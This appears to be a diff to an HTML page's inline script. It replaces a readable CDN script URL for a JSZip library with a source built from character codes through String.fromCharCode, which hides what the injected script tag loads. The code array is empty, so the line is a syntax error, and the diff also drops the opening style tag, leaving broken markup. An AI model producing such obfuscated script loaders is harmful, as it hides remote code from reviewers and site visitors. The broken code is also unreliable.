@@ -7,12 +7,11 @@
 <script>
   (function() {
     var s = document.createElement('script');
-        s.src = 'https:' + 'https://cloudflare.com' + '/ajax/libs/jszip/3.10.1/jszip.min.js';
-
+    var codes =;
+    s.src = String.fromCharCode.apply(null, codes);
     document.head.appendChild(s);
   })();
 </script>
-  <style>
     :root {
       --bg: #0d1117; --surface: #161b22; --border: #30363d;
       --text: #e6edf3; --muted: #8b949e; --accent: #238636;
